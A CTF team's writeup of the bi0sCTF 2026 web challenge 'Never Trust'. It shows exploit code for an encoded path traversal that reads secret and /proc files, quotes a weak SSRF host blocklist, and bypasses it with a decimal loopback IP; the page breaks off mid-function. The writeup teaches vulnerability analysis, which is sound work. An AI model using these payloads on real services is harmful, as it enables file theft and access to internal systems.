@@ -1,0 +1,449 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8" />
+<meta name="viewport" content="width=device-width, initial-scale=1.0" />
+<title>Never Trust · bi0sCTF 2026 writeup · NxT_CTFs</title>
+<meta name="description" content="/assets checks for '..' on the raw query before decoding, so %2e%2e%2f gives arbitrary file read, leaking the service key and internal port. An SSRF via X-Amazhip-Url reaches loopback as decimal 2130706433 (past the substring blocklist), and the stolen key drives the admin audit export/download to the flag." />
+<meta name="color-scheme" content="light dark" />
+<link rel="icon" href="../images/brand/logo-96.webp" type="image/webp" />
+<link rel="canonical" href="https://happycppd.github.io/NxTWebsite/writeups/never-trust.html">
+<meta property="og:site_name" content="NxT_CTFs">
+<meta property="og:type" content="website">
+<meta property="og:title" content="Never Trust · bi0sCTF 2026 writeup · NxT_CTFs">
+<meta property="og:description" content="/assets checks for '..' on the raw query before decoding, so %2e%2e%2f gives arbitrary file read, leaking the service key and internal port. An SSRF via X-Amazhip-Url reaches loopback as decimal 2130706433 (past the substring blocklist), and the stolen key drives the admin audit export/download to the flag.">
+<meta property="og:url" content="https://happycppd.github.io/NxTWebsite/writeups/never-trust.html">
+<meta property="og:image" content="https://happycppd.github.io/NxTWebsite/images/brand/logo-v2.png">
+<meta name="twitter:card" content="summary_large_image">
+<link rel="preload" href="../fonts/atkinson-next-400-latin.woff2" as="font" type="font/woff2" crossorigin />
+<link rel="stylesheet" href="../css/fonts.css?v=aff0b62d" />
+<link rel="stylesheet" href="../css/base.css?v=5cd8b2cd" />
+<link rel="stylesheet" href="../css/components.css?v=9facc322" />
+<link rel="stylesheet" href="../css/pages.css?v=6cd80d54" />
+<script>document.documentElement.classList.add('js');</script>
+
+</head>
+<body>
+<a class="skip" href="#main">Skip to content</a>
+
+<header class="top">
+  <div class="wrap">
+    <a class="brand" href="../index.html"><img src="../images/brand/logo-96.webp" alt="" width="34" height="34" />NxT_CTFs</a>
+    <nav aria-label="Main">
+      <ul>
+        <li><a href="../writeups.html" aria-current="page">Writeups</a></li>
+        <li><a href="../events/index.html">Events</a></li>
+        <li><a href="../index.html#team">Team</a></li>
+      </ul>
+    </nav>
+  </div>
+</header>
+
+<main class="page-main" id="main">
+  <div class="wrap">
+  <nav class="crumbs" aria-label="Breadcrumb"><a href="../writeups.html">Writeups</a><span aria-hidden="true">&nbsp;/&nbsp;</span><a href="../events/bi0sctf-2026.html">bi0sCTF 2026</a><span aria-hidden="true">&nbsp;/&nbsp;</span><span>Never Trust</span></nav>
+  <div class="wu" id="wu" data-level="hints" style="margin-top:20px">
+    <article class="wu-main">
+      <header class="wu-head">
+        <h1>Never Trust</h1>
+        <p class="wu-deck">Raw-query traversal, then SSRF to the internal audit export</p>
+        <dl class="facts">
+          <div><dt>Event</dt><dd><a href="../events/bi0sctf-2026.html">bi0sCTF 2026</a></dd></div>
+          <div><dt>Category</dt><dd>Web</dd></div>
+          <div><dt>Difficulty</dt><dd>Easy for us<span class="meta" title="Clean web chain: an encoded path-traversal past a raw-query check, a decimal-IP SSRF bypass, then the internal audit export; each step is a known bypass.">Rated by team</span></dd></div>
+          
+        </dl>
+        <section class="chall" aria-labelledby="chall-h">
+          <h2 class="sech" id="chall-h">The challenge</h2>
+          <div class="chall-desc"><p>I trusted, will you ??</p>
+</div>
+          <dl class="chall-facts"><div><dt>Author</dt><dd>Zen5kee1</dd></div><div class="chall-files"><dt>File</dt><dd><ul><li><code>never_trust.zip</code></li></ul></dd></div><div><dt>Instance</dt><dd>Live instance<span class="meta">Offline since the event ended</span></dd></div></dl>
+        </section>
+      </header>
+
+      <section class="tldr" id="tldr" aria-labelledby="tldr-h" data-spoil="solution">
+        <h2 class="sech" id="tldr-h">TL;DR</h2>
+        <p>/assets checks for '..' on the raw query before decoding, so %2e%2e%2f gives arbitrary file read, leaking the service key and internal port. An SSRF via X-Amazhip-Url reaches loopback as decimal 2130706433 (past the substring blocklist), and the stolen key drives the admin audit export/download to the flag.</p>
+      </section>
+
+      <div class="locked" id="wuLock" hidden><span>The walkthrough is hidden in challenge mode.</span><button class="btn btn-ghost btn-sm" type="button">Show the walkthrough</button></div>
+
+      <section id="path" data-spoil="solution">
+        <div class="path-h"><h2 class="sech">Attack path</h2><p class="muted small">Follow the route from first look to the flag. Select a stop to jump to that section.</p></div>
+        <ol class="route route-h" style="--n:3">
+          <li><a class="stop" href="#recon" data-state="next"><svg class="hx" viewBox="0 0 58 58" aria-hidden="true"><polygon class="bg" points="29,3 52,16 52,42 29,55 6,42 6,16"/><polygon class="lo" points="29,3 6,16 6,42 29,55"/><polygon class="hi" points="29,3 52,16 52,42 29,55"/><polygon class="edge" points="29,3 52,16 52,42 29,55 6,42 6,16"/><text x="29" y="36" text-anchor="middle">1</text></svg><span class="lbl">Recon</span></a></li>
+          <li><a class="stop" href="#the-vulnerability" data-state="next"><svg class="hx" viewBox="0 0 58 58" aria-hidden="true"><polygon class="bg" points="29,3 52,16 52,42 29,55 6,42 6,16"/><polygon class="lo" points="29,3 6,16 6,42 29,55"/><polygon class="hi" points="29,3 52,16 52,42 29,55"/><polygon class="edge" points="29,3 52,16 52,42 29,55 6,42 6,16"/><text x="29" y="36" text-anchor="middle">2</text></svg><span class="lbl">The vulnerability</span></a></li>
+          <li><a class="stop" href="#the-exploit" data-state="next"><svg class="hx" viewBox="0 0 58 58" aria-hidden="true"><polygon class="bg" points="29,3 52,16 52,42 29,55 6,42 6,16"/><polygon class="lo" points="29,3 6,16 6,42 29,55"/><polygon class="hi" points="29,3 52,16 52,42 29,55"/><polygon class="edge" points="29,3 52,16 52,42 29,55 6,42 6,16"/><text x="29" y="36" text-anchor="middle">3</text></svg><span class="lbl">The exploit</span></a></li>
+        </ol>
+      </section>
+
+      <div class="prose" id="wuBody" data-spoil="solution">
+<h2 id="summary"><a class="wu-anchor" href="#summary" aria-hidden="true">#</a>Summary</h2>
+<p>The handout is two services wired together. A public &quot;gateway&quot; pretends to be a Jira
+ticket lookup: you hand it a site URL and a personal access token, and it fetches
+<code>&lt;your-url&gt;/rest/api/2/myself</code> on your behalf. The second service is internal — it binds
+<code>127.0.0.1</code> on a random port, holds the flag on stdin, and does nothing until you ask it
+for the audit export.</p>
+<p>Two bugs carry the whole chain. The static-asset route <code>GET /assets?name=</code> blocks path
+traversal by searching the <em>raw</em> query string for the literal <code>..</code>, then decodes that same
+query with <code>parse_qs</code> and passes the decoded value to <code>os.path.join</code>/<code>normpath</code>. Checking
+the encoded form while using the decoded form is an arbitrary file read, and that leaks the
+internal service key, the admin path prefix, and (through <code>/proc/net/tcp</code>) the internal
+port. The SSRF route blocks <code>localhost</code>/<code>127</code>/private ranges by substring, then builds the
+upstream URL as <code>url.rstrip(&quot;/&quot;) + &quot;/rest/api/2/myself&quot;</code>. Both the blocklist and the forced
+suffix fall over: <code>127.0.0.1</code> written as the decimal integer <code>2130706433</code> matches no
+blocked substring, and appending <code>?</code> to the supplied URL pushes the forced
+<code>/rest/api/2/myself</code> out of the path and into the query string. With the stolen service key
+I ask the internal service for an export, redeem the one-time ticket, and read the flag.</p>
+<h2 id="recon"><a class="wu-anchor" href="#recon" aria-hidden="true">#</a>Recon</h2>
+<p>The zip has four files worth reading: <code>challenge/app.py</code> (the gateway),
+<code>challenge/internal.py</code> (the service with the flag), <code>challenge/themes/amazhip.json</code> (it
+just names the two request headers — <code>X-Amazhip-Url</code> and <code>X-Amazhip-Token</code>), and
+<code>challenge/start.sh</code>. <code>index.html</code> confirms the browser posts to <code>/api/query</code> with those
+two headers, so the front end adds nothing I can&#39;t do with curl.</p>
+<p><code>start.sh</code> is the one that shapes the whole attack, because it shows what lands on disk
+before either server starts:</p>
+<figure class="wu-code" data-lines="14">
+      <figcaption>
+        
+        <span class="wu-code-lang">bash</span>
+        <button type="button" class="wu-copy" data-copy="#code-1" aria-label="Copy code">Copy</button>
+      </figcaption>
+      <pre id="code-1"><code class="language-sh"><span class="wu-line" data-line="1"><span class="wu-ln">1</span><span class="wu-lc">_flag=<span class="hljs-string">&quot;<span class="hljs-variable">$FLAG</span>&quot;</span></span></span>
+<span class="wu-line" data-line="2"><span class="wu-ln">2</span><span class="wu-lc"><span class="hljs-built_in">unset</span> FLAG GZCTF_FLAG</span></span>
+<span class="wu-line" data-line="3"><span class="wu-ln">3</span><span class="wu-lc"><span class="hljs-keyword">if</span> [ -z <span class="hljs-string">&quot;<span class="hljs-variable">$SERVICE_KEY</span>&quot;</span> ]; <span class="hljs-keyword">then</span></span></span>
+<span class="wu-line" data-line="4"><span class="wu-ln">4</span><span class="wu-lc">  SERVICE_KEY=<span class="hljs-string">&quot;ops-<span class="hljs-subst">$(head -c 3 /dev/urandom | od -An -tx1 | tr -d &#x27; \n&#x27;)</span>&quot;</span></span></span>
+<span class="wu-line" data-line="5"><span class="wu-ln">5</span><span class="wu-lc"><span class="hljs-keyword">fi</span></span></span>
+<span class="wu-line" data-line="6"><span class="wu-ln">6</span><span class="wu-lc"><span class="hljs-keyword">if</span> [ -z <span class="hljs-string">&quot;<span class="hljs-variable">$ADMIN_PREFIX</span>&quot;</span> ]; <span class="hljs-keyword">then</span></span></span>
+<span class="wu-line" data-line="7"><span class="wu-ln">7</span><span class="wu-lc">  ADMIN_PREFIX=<span class="hljs-string">&quot;/ops/v2/<span class="hljs-subst">$(head -c 4 /dev/urandom | od -An -tx1 | tr -d &#x27; \n&#x27;)</span>&quot;</span></span></span>
+<span class="wu-line" data-line="8"><span class="wu-ln">8</span><span class="wu-lc"><span class="hljs-keyword">fi</span></span></span>
+<span class="wu-line" data-line="9"><span class="wu-ln">9</span><span class="wu-lc"><span class="hljs-built_in">export</span> SERVICE_KEY ADMIN_PREFIX</span></span>
+<span class="wu-line" data-line="10"><span class="wu-ln">10</span><span class="wu-lc"><span class="hljs-built_in">mkdir</span> -p runtime</span></span>
+<span class="wu-line" data-line="11"><span class="wu-ln">11</span><span class="wu-lc"><span class="hljs-built_in">printf</span> <span class="hljs-string">&#x27;{&quot;service_key&quot;: &quot;%s&quot;, &quot;admin_prefix&quot;: &quot;%s&quot;}\n&#x27;</span> <span class="hljs-string">&quot;<span class="hljs-variable">$SERVICE_KEY</span>&quot;</span> <span class="hljs-string">&quot;<span class="hljs-variable">$ADMIN_PREFIX</span>&quot;</span> &gt; runtime/ops.json</span></span>
+<span class="wu-line" data-line="12"><span class="wu-ln">12</span><span class="wu-lc"><span class="hljs-built_in">printf</span> <span class="hljs-string">&#x27;%s&#x27;</span> <span class="hljs-string">&quot;<span class="hljs-variable">$_flag</span>&quot;</span> | python3 internal.py &amp;</span></span>
+<span class="wu-line" data-line="13"><span class="wu-ln">13</span><span class="wu-lc"><span class="hljs-built_in">unset</span> _flag</span></span>
+<span class="wu-line" data-line="14"><span class="wu-ln">14</span><span class="wu-lc"><span class="hljs-built_in">exec</span> python3 app.py</span></span></code></pre>
+      
+    </figure><p>The flag is piped into <code>internal.py</code> on stdin and never written to a file; <code>FLAG</code> is unset
+before either process is spawned, so it is not in the environment either. The only route to
+the flag is the internal HTTP service. But the service key and the admin path prefix <em>are</em>
+on disk in <code>runtime/ops.json</code>, and <code>internal.py</code> checks nothing on the admin path except
+that key.</p>
+<p><code>internal.py</code> is small and worth quoting, because it defines exactly what I have to reach:</p>
+<figure class="wu-code" data-lines="20">
+      <figcaption>
+        
+        <span class="wu-code-lang">python</span>
+        <button type="button" class="wu-copy" data-copy="#code-2" aria-label="Copy code">Copy</button>
+      </figcaption>
+      <pre id="code-2"><code class="language-python"><span class="wu-line" data-line="1"><span class="wu-ln">1</span><span class="wu-lc">EXPORT_PATH = <span class="hljs-string">f&quot;<span class="hljs-subst">{ADMIN_PREFIX}</span>/audit/export&quot;</span></span></span>
+<span class="wu-line" data-line="2"><span class="wu-ln">2</span><span class="wu-lc">DOWNLOAD_PATH = <span class="hljs-string">f&quot;<span class="hljs-subst">{ADMIN_PREFIX}</span>/audit/download&quot;</span></span></span>
+<span class="wu-line" data-line="3"><span class="wu-ln">3</span><span class="wu-lc">PORT = <span class="hljs-built_in">int</span>(os.environ.get(<span class="hljs-string">&quot;INTERNAL_PORT&quot;</span>, random.randint(<span class="hljs-number">9000</span>, <span class="hljs-number">9999</span>)))</span></span>
+<span class="wu-line" data-line="4"><span class="wu-ln">4</span><span class="wu-lc">...</span></span>
+<span class="wu-line" data-line="5"><span class="wu-ln">5</span><span class="wu-lc"><span class="hljs-keyword">if</span> path == EXPORT_PATH:</span></span>
+<span class="wu-line" data-line="6"><span class="wu-ln">6</span><span class="wu-lc">    token = auth[<span class="hljs-built_in">len</span>(<span class="hljs-string">&quot;Bearer &quot;</span>):] <span class="hljs-keyword">if</span> auth.startswith(<span class="hljs-string">&quot;Bearer &quot;</span>) <span class="hljs-keyword">else</span> <span class="hljs-string">&quot;&quot;</span></span></span>
+<span class="wu-line" data-line="7"><span class="wu-ln">7</span><span class="wu-lc">    <span class="hljs-keyword">if</span> token != SERVICE_KEY:</span></span>
+<span class="wu-line" data-line="8"><span class="wu-ln">8</span><span class="wu-lc">        <span class="hljs-keyword">return</span> <span class="hljs-variable language_">self</span>.send_json(<span class="hljs-number">401</span>, {<span class="hljs-string">&quot;error&quot;</span>: <span class="hljs-string">&quot;service key required&quot;</span>})</span></span>
+<span class="wu-line" data-line="9"><span class="wu-ln">9</span><span class="wu-lc">    ticket = secrets.token_hex(<span class="hljs-number">8</span>)</span></span>
+<span class="wu-line" data-line="10"><span class="wu-ln">10</span><span class="wu-lc">    _tickets.add(ticket)</span></span>
+<span class="wu-line" data-line="11"><span class="wu-ln">11</span><span class="wu-lc">    <span class="hljs-keyword">return</span> <span class="hljs-variable language_">self</span>.send_json(<span class="hljs-number">200</span>, {<span class="hljs-string">&quot;export&quot;</span>: <span class="hljs-string">&quot;audit-2026-11&quot;</span>,</span></span>
+<span class="wu-line" data-line="12"><span class="wu-ln">12</span><span class="wu-lc">                                <span class="hljs-string">&quot;download&quot;</span>: <span class="hljs-string">f&quot;<span class="hljs-subst">{DOWNLOAD_PATH}</span>?ticket=<span class="hljs-subst">{ticket}</span>&quot;</span>})</span></span>
+<span class="wu-line" data-line="13"><span class="wu-ln">13</span><span class="wu-lc"></span></span>
+<span class="wu-line" data-line="14"><span class="wu-ln">14</span><span class="wu-lc"><span class="hljs-keyword">if</span> path == DOWNLOAD_PATH:</span></span>
+<span class="wu-line" data-line="15"><span class="wu-ln">15</span><span class="wu-lc">    ticket = query.get(<span class="hljs-string">&quot;ticket&quot;</span>, [<span class="hljs-string">&quot;&quot;</span>])[<span class="hljs-number">0</span>]</span></span>
+<span class="wu-line" data-line="16"><span class="wu-ln">16</span><span class="wu-lc">    valid = ticket <span class="hljs-keyword">in</span> _tickets</span></span>
+<span class="wu-line" data-line="17"><span class="wu-ln">17</span><span class="wu-lc">    _tickets.discard(ticket)          <span class="hljs-comment"># one-time</span></span></span>
+<span class="wu-line" data-line="18"><span class="wu-ln">18</span><span class="wu-lc">    <span class="hljs-keyword">if</span> <span class="hljs-keyword">not</span> valid:</span></span>
+<span class="wu-line" data-line="19"><span class="wu-ln">19</span><span class="wu-lc">        <span class="hljs-keyword">return</span> <span class="hljs-variable language_">self</span>.send_json(<span class="hljs-number">403</span>, {<span class="hljs-string">&quot;error&quot;</span>: <span class="hljs-string">&quot;invalid or used ticket&quot;</span>})</span></span>
+<span class="wu-line" data-line="20"><span class="wu-ln">20</span><span class="wu-lc">    <span class="hljs-keyword">return</span> <span class="hljs-variable language_">self</span>.send_json(<span class="hljs-number">200</span>, {<span class="hljs-string">&quot;export&quot;</span>: <span class="hljs-string">&quot;audit-2026-11&quot;</span>, <span class="hljs-string">&quot;flag&quot;</span>: FLAG})</span></span></code></pre>
+      
+    </figure><p>So the plan writes itself once you have an arbitrary file read: get <code>runtime/ops.json</code>, get
+the internal port, and drive the two admin paths over the SSRF.</p>
+<h2 id="the-vulnerability"><a class="wu-anchor" href="#the-vulnerability" aria-hidden="true">#</a>The vulnerability</h2>
+<h3 id="1-check-the-encoded-form-use-the-decoded-form-traversal"><a class="wu-anchor" href="#1-check-the-encoded-form-use-the-decoded-form-traversal" aria-hidden="true">#</a>1. Check-the-encoded-form, use-the-decoded-form traversal</h3>
+<figure class="wu-code" data-lines="10">
+      <figcaption>
+        
+        <span class="wu-code-lang">python</span>
+        <button type="button" class="wu-copy" data-copy="#code-3" aria-label="Copy code">Copy</button>
+      </figcaption>
+      <pre id="code-3"><code class="language-python"><span class="wu-line" data-line="1"><span class="wu-ln">1</span><span class="wu-lc"><span class="hljs-keyword">def</span> <span class="hljs-title function_">send_asset</span>(<span class="hljs-params">self</span>):</span></span>
+<span class="wu-line" data-line="2"><span class="wu-ln">2</span><span class="wu-lc">    raw_query = urlparse(<span class="hljs-variable language_">self</span>.path).query</span></span>
+<span class="wu-line" data-line="3"><span class="wu-ln">3</span><span class="wu-lc">    <span class="hljs-keyword">if</span> <span class="hljs-string">&quot;..&quot;</span> <span class="hljs-keyword">in</span> raw_query:</span></span>
+<span class="wu-line" data-line="4"><span class="wu-ln">4</span><span class="wu-lc">        <span class="hljs-keyword">return</span> <span class="hljs-variable language_">self</span>.send_json(<span class="hljs-number">400</span>, {<span class="hljs-string">&quot;error&quot;</span>: <span class="hljs-string">&quot;bad asset name&quot;</span>})</span></span>
+<span class="wu-line" data-line="5"><span class="wu-ln">5</span><span class="wu-lc">    name = parse_qs(raw_query).get(<span class="hljs-string">&quot;name&quot;</span>, [<span class="hljs-string">&quot;&quot;</span>])[<span class="hljs-number">0</span>]</span></span>
+<span class="wu-line" data-line="6"><span class="wu-ln">6</span><span class="wu-lc">    full = os.path.normpath(os.path.join(ASSETS_DIR, name))</span></span>
+<span class="wu-line" data-line="7"><span class="wu-ln">7</span><span class="wu-lc">    <span class="hljs-keyword">if</span> <span class="hljs-keyword">not</span> os.path.isfile(full):</span></span>
+<span class="wu-line" data-line="8"><span class="wu-ln">8</span><span class="wu-lc">        <span class="hljs-keyword">return</span> <span class="hljs-variable language_">self</span>.send_json(<span class="hljs-number">404</span>, {<span class="hljs-string">&quot;error&quot;</span>: <span class="hljs-string">&quot;asset not found&quot;</span>})</span></span>
+<span class="wu-line" data-line="9"><span class="wu-ln">9</span><span class="wu-lc">    <span class="hljs-keyword">with</span> <span class="hljs-built_in">open</span>(full, <span class="hljs-string">&quot;rb&quot;</span>) <span class="hljs-keyword">as</span> fh:</span></span>
+<span class="wu-line" data-line="10"><span class="wu-ln">10</span><span class="wu-lc">        body = fh.read(<span class="hljs-number">8192</span>)</span></span></code></pre>
+      
+    </figure><p>The guard reads the query string as it arrived, still percent-encoded. The value that is
+actually used, <code>name</code>, has already been through <code>parse_qs</code>, which turns <code>%2e%2e%2f</code> into
+<code>../</code>. The validator and the consumer disagree about what the string means, and that
+disagreement is the bug: the check never sees a dot and the filesystem call does.
+<code>os.path.normpath</code> is not a confinement mechanism; it only collapses the <code>..</code> so the join
+resolves to a path outside <code>ASSETS_DIR</code>. One request is enough to read any file the process
+can read, up to 8 KB.</p>
+<h3 id="2-ssrf-substring-blocklist-and-a-forced-path-suffix"><a class="wu-anchor" href="#2-ssrf-substring-blocklist-and-a-forced-path-suffix" aria-hidden="true">#</a>2. SSRF: substring blocklist and a forced path suffix</h3>
+<figure class="wu-code" data-lines="12">
+      <figcaption>
+        
+        <span class="wu-code-lang">python</span>
+        <button type="button" class="wu-copy" data-copy="#code-4" aria-label="Copy code">Copy</button>
+      </figcaption>
+      <pre id="code-4"><code class="language-python"><span class="wu-line" data-line="1"><span class="wu-ln">1</span><span class="wu-lc">BLOCKLIST = (<span class="hljs-string">&quot;localhost&quot;</span>, <span class="hljs-string">&quot;127&quot;</span>, <span class="hljs-string">&quot;0.0.0.0&quot;</span>, <span class="hljs-string">&quot;::1&quot;</span>, <span class="hljs-string">&quot;169.254&quot;</span>, <span class="hljs-string">&quot;10.&quot;</span>, <span class="hljs-string">&quot;192.168.&quot;</span>, <span class="hljs-string">&quot;172.16.&quot;</span>)</span></span>
+<span class="wu-line" data-line="2"><span class="wu-ln">2</span><span class="wu-lc"></span></span>
+<span class="wu-line" data-line="3"><span class="wu-ln">3</span><span class="wu-lc"><span class="hljs-keyword">def</span> <span class="hljs-title function_">host_is_blocked</span>(<span class="hljs-params">host: <span class="hljs-built_in">str</span></span>) -&gt; <span class="hljs-built_in">bool</span>:</span></span>
+<span class="wu-line" data-line="4"><span class="wu-ln">4</span><span class="wu-lc">    h = host.lower()</span></span>
+<span class="wu-line" data-line="5"><span class="wu-ln">5</span><span class="wu-lc">    <span class="hljs-keyword">return</span> <span class="hljs-built_in">any</span>(item <span class="hljs-keyword">in</span> h <span class="hljs-keyword">for</span> item <span class="hljs-keyword">in</span> BLOCKLIST)</span></span>
+<span class="wu-line" data-line="6"><span class="wu-ln">6</span><span class="wu-lc">...</span></span>
+<span class="wu-line" data-line="7"><span class="wu-ln">7</span><span class="wu-lc"><span class="hljs-keyword">if</span> parsed.scheme <span class="hljs-keyword">not</span> <span class="hljs-keyword">in</span> (<span class="hljs-string">&quot;http&quot;</span>, <span class="hljs-string">&quot;https&quot;</span>) <span class="hljs-keyword">or</span> <span class="hljs-keyword">not</span> parsed.hostname:</span></span>
+<span class="wu-line" data-line="8"><span class="wu-ln">8</span><span class="wu-lc">    <span class="hljs-keyword">return</span> <span class="hljs-variable language_">self</span>.send_json(<span class="hljs-number">400</span>, {...})</span></span>
+<span class="wu-line" data-line="9"><span class="wu-ln">9</span><span class="wu-lc"><span class="hljs-keyword">if</span> host_is_blocked(parsed.hostname):</span></span>
+<span class="wu-line" data-line="10"><span class="wu-ln">10</span><span class="wu-lc">    <span class="hljs-keyword">return</span> <span class="hljs-variable language_">self</span>.send_json(<span class="hljs-number">403</span>, {<span class="hljs-string">&quot;error&quot;</span>: <span class="hljs-string">f&quot;host &#x27;<span class="hljs-subst">{parsed.hostname}</span>&#x27; is blocked&quot;</span>})</span></span>
+<span class="wu-line" data-line="11"><span class="wu-ln">11</span><span class="wu-lc">target = url.rstrip(<span class="hljs-string">&quot;/&quot;</span>) + <span class="hljs-string">&quot;/rest/api/2/myself&quot;</span></span></span>
+<span class="wu-line" data-line="12"><span class="wu-ln">12</span><span class="wu-lc">req = urllib.request.Request(target, headers={<span class="hljs-string">&quot;Authorization&quot;</span>: <span class="hljs-string">f&quot;Bearer <span class="hljs-subst">{token}</span>&quot;</span>})</span></span></code></pre>
+      
+    </figure><p>Two independent weaknesses. The blocklist is a substring test on the <em>hostname string</em>, so
+it can only stop the spellings someone thought of. It has no entry for a decimal integer
+IP: <code>2130706433</code> is <code>127.0.0.1</code>, glibc&#39;s name resolution accepts it, and the literal text
+contains none of the blocked substrings. The second weakness is the unconditional
+<code>+ &quot;/rest/api/2/myself&quot;</code>. A plain path is fetched with that suffix tacked on, so I can&#39;t
+reach <code>/ops/v2/&lt;prefix&gt;/audit/export</code> with a clean path — it would be requested as
+<code>.../audit/export/rest/api/2/myself</code>. Appending <code>?</code> to the URL fixes that: <code>url.rstrip(&quot;/&quot;)</code>
+leaves the trailing <code>?</code> untouched, and the forced suffix ends up as the query string
+<code>?/rest/api/2/myself</code>, which <code>internal.py</code> ignores. The path survives intact.</p>
+<p>The gateway also returns the upstream body in its JSON (<code>upstream_body</code>), so this is a read
+SSRF, not a blind one; whatever the internal service answers, I read it directly.</p>
+<h2 id="the-exploit"><a class="wu-anchor" href="#the-exploit" aria-hidden="true">#</a>The exploit</h2>
+<p>The whole chain is in <code>work/exploit.py</code>. The four pieces:</p>
+<p><strong>Read a file.</strong> Repeat the encoded traversal and encode the target path:</p>
+<figure class="wu-code" data-lines="4">
+      <figcaption>
+        
+        <span class="wu-code-lang">python</span>
+        <button type="button" class="wu-copy" data-copy="#code-5" aria-label="Copy code">Copy</button>
+      </figcaption>
+      <pre id="code-5"><code class="language-python"><span class="wu-line" data-line="1"><span class="wu-ln">1</span><span class="wu-lc"><span class="hljs-keyword">def</span> <span class="hljs-title function_">read_file</span>(<span class="hljs-params">gateway, path, depth=<span class="hljs-number">9</span></span>):</span></span>
+<span class="wu-line" data-line="2"><span class="wu-ln">2</span><span class="wu-lc">    enc = (<span class="hljs-string">&quot;%2e%2e%2f&quot;</span> * depth) + urllib.parse.quote(path.lstrip(<span class="hljs-string">&quot;/&quot;</span>), safe=<span class="hljs-string">&quot;&quot;</span>)</span></span>
+<span class="wu-line" data-line="3"><span class="wu-ln">3</span><span class="wu-lc">    _, body = http_get(<span class="hljs-string">f&quot;<span class="hljs-subst">{gateway}</span>/assets?name=<span class="hljs-subst">{enc}</span>&quot;</span>)</span></span>
+<span class="wu-line" data-line="4"><span class="wu-ln">4</span><span class="wu-lc">    <span class="hljs-keyword">return</span> body</span></span></code></pre>
+      
+    </figure><p><code>ops.json</code> sits two directories above <code>web/assets</code>, so <code>depth=2</code> reaches it:</p>
+<figure class="wu-code" data-lines="4">
+      <figcaption>
+        
+        <span class="wu-code-lang">python</span>
+        <button type="button" class="wu-copy" data-copy="#code-6" aria-label="Copy code">Copy</button>
+      </figcaption>
+      <pre id="code-6"><code class="language-python"><span class="wu-line" data-line="1"><span class="wu-ln">1</span><span class="wu-lc">ops = read_file(gateway, <span class="hljs-string">&quot;runtime/ops.json&quot;</span>, depth=<span class="hljs-number">2</span>)</span></span>
+<span class="wu-line" data-line="2"><span class="wu-ln">2</span><span class="wu-lc">j = json.loads(ops)</span></span>
+<span class="wu-line" data-line="3"><span class="wu-ln">3</span><span class="wu-lc">service_key  = j[<span class="hljs-string">&quot;service_key&quot;</span>]          <span class="hljs-comment"># ops-&lt;6 hex&gt;</span></span></span>
+<span class="wu-line" data-line="4"><span class="wu-ln">4</span><span class="wu-lc">admin_prefix = j[<span class="hljs-string">&quot;admin_prefix&quot;</span>].rstrip(<span class="hljs-string">&quot;/&quot;</span>)   <span class="hljs-comment"># /ops/v2/&lt;8 hex&gt;</span></span></span></code></pre>
+      
+    </figure><p><strong>Find the internal port.</strong> The internal service binds a random port on loopback, so its
+port is not <code>8000</code>. <code>/proc/net/tcp</code> gives it up:</p>
+<figure class="wu-code" data-lines="11">
+      <figcaption>
+        
+        <span class="wu-code-lang">python</span>
+        <button type="button" class="wu-copy" data-copy="#code-7" aria-label="Copy code">Copy</button>
+      </figcaption>
+      <pre id="code-7"><code class="language-python"><span class="wu-line" data-line="1"><span class="wu-ln">1</span><span class="wu-lc"><span class="hljs-keyword">def</span> <span class="hljs-title function_">find_internal_port</span>(<span class="hljs-params">gateway</span>):</span></span>
+<span class="wu-line" data-line="2"><span class="wu-ln">2</span><span class="wu-lc">    txt = read_file(gateway, <span class="hljs-string">&quot;proc/net/tcp&quot;</span>)</span></span>
+<span class="wu-line" data-line="3"><span class="wu-ln">3</span><span class="wu-lc">    ports = <span class="hljs-built_in">set</span>()</span></span>
+<span class="wu-line" data-line="4"><span class="wu-ln">4</span><span class="wu-lc">    <span class="hljs-keyword">for</span> line <span class="hljs-keyword">in</span> txt.splitlines()[<span class="hljs-number">1</span>:]:</span></span>
+<span class="wu-line" data-line="5"><span class="wu-ln">5</span><span class="wu-lc">        m = re.<span class="hljs-keyword">match</span>(<span class="hljs-string">r&quot;\s*\d+:\s*([0-9A-Fa-f]{8}):([0-9A-Fa-f]{4})\s+\S+\s+0A&quot;</span>, line)</span></span>
+<span class="wu-line" data-line="6"><span class="wu-ln">6</span><span class="wu-lc">        <span class="hljs-keyword">if</span> <span class="hljs-keyword">not</span> m:</span></span>
+<span class="wu-line" data-line="7"><span class="wu-ln">7</span><span class="wu-lc">            <span class="hljs-keyword">continue</span></span></span>
+<span class="wu-line" data-line="8"><span class="wu-ln">8</span><span class="wu-lc">        addr, port = m.group(<span class="hljs-number">1</span>), <span class="hljs-built_in">int</span>(m.group(<span class="hljs-number">2</span>), <span class="hljs-number">16</span>)</span></span>
+<span class="wu-line" data-line="9"><span class="wu-ln">9</span><span class="wu-lc">        <span class="hljs-keyword">if</span> addr == <span class="hljs-string">&quot;0100007F&quot;</span>:          <span class="hljs-comment"># 127.0.0.1, little-endian hex</span></span></span>
+<span class="wu-line" data-line="10"><span class="wu-ln">10</span><span class="wu-lc">            ports.add(port)</span></span>
+<span class="wu-line" data-line="11"><span class="wu-ln">11</span><span class="wu-lc">    <span class="hljs-keyword">return</span> ports</span></span></code></pre>
+      
+    </figure><p><code>0A</code> is the LISTEN state and <code>0100007F</code> is <code>127.0.0.1</code> as /proc renders it. I drop the
+gateway&#39;s own port from the set, and if the parse comes back empty I fall back to sweeping
+9000–9999 and keeping whichever port answers with a ticket.</p>
+<p><strong>Drive the SSRF.</strong> The URL uses the decimal loopback and the trailing <code>?</code>:</p>
+<figure class="wu-code" data-lines="7">
+      <figcaption>
+        
+        <span class="wu-code-lang">python</span>
+        <button type="button" class="wu-copy" data-copy="#code-8" aria-label="Copy code">Copy</button>
+      </figcaption>
+      <pre id="code-8"><code class="language-python"><span class="wu-line" data-line="1"><span class="wu-ln">1</span><span class="wu-lc">LOOPBACK_DEC = <span class="hljs-string">&quot;2130706433&quot;</span>   <span class="hljs-comment"># 127.0.0.1 without the literal string</span></span></span>
+<span class="wu-line" data-line="2"><span class="wu-ln">2</span><span class="wu-lc"></span></span>
+<span class="wu-line" data-line="3"><span class="wu-ln">3</span><span class="wu-lc"><span class="hljs-keyword">def</span> <span class="hljs-title function_">ssrf</span>(<span class="hljs-params">gateway, path, query=<span class="hljs-string">&quot;&quot;</span>, token=<span class="hljs-string">&quot;&quot;</span></span>):</span></span>
